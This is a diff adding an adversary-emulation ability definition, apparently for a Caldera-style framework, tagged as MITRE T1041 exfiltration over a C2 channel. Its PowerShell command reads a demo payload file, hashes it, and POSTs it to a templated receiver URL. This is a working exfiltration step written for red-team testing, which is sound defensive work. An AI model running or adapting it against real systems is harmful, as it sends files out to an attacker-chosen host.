@@ -1,0 +1,32 @@
+- id: exfil-send-000000000023
+  name: Transfer Payload to Internal Receiver with Receipt
+  description: Sends the prepared payload to the approved internal receiver and prints the receiver receipt for the hash comparison.
+  repeatable: false
+  executors:
+  - name: psh
+    platform: windows
+    command: '$ErrorActionPreference = ''Stop''
+
+      $dir = ''#{exfil_dir}''
+
+      $file = "$dir\payload_demo.txt"
+
+      if (-not (Test-Path $file)) { Write-Output ''EP03_EXFIL_ERROR payload_missing''; exit 1 }
+
+      $bytes = [System.IO.File]::ReadAllBytes($file)
+
+      $sha = (Get-FileHash -Algorithm SHA256 $file).Hash
+
+      $resp = Invoke-WebRequest -UseBasicParsing -Method Post -Uri ''#{receiver_url}/exfil'' -Body $bytes -ContentType ''text/plain'' -Headers @{ ''X-Demo-Name'' = ''payload_demo.txt''; ''X-Demo-SHA256''
+      = $sha } -TimeoutSec 10
+
+      Write-Output ("EP03_EXFIL_SENT sha=" + $sha + " bytes=" + $bytes.Length + " status=" + $resp.StatusCode)
+
+      Write-Output $resp.Content
+
+      if ($resp.StatusCode -ne 200) { exit 1 }
+
+      exit 0'
+    timeout: 60
+  technique_id: T1041
+  technique_name: Exfiltration Over C2 Channel
